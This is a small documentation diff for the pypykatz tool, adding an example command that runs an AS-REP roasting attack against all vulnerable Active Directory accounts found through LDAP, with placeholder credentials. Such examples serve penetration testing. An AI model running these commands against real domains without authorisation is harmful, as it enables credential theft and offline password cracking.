@@ -25,4 +25,4 @@ None
 
 ## Examples
 * `pypykatz kerberos asreproast 10.10.10.2 asreptest@test.corp`: Performs the asreproast attack against user `asreptest@test.corp` and prints the resulting ticket to the command line in hashcat format
-
+* `pypykatz kerberos asreproast 10.10.10.2 --ldap 'ldap+ntlm-password://TEST\victim:Passw0rd!1@10.10.10.2'`: Performs the asreproast attack against all vulnerable targets loaded via LDAP
